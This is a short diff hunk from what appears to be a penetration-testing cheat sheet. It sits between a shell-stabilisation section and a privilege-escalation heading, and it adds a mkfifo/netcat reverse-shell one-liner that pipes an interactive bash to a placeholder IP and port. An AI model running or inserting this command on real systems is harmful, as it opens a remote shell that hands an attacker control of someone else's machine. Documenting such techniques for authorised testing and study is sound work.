@@ -308,6 +308,9 @@ CTRL + z
 $ stty raw -echo; fg
 $ export TERM=xterm
 ```
+```
+$ rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc <IP> <PORT> >/tmp/f
+```
 
 Find files or ways to escalate privileges
 ```bash
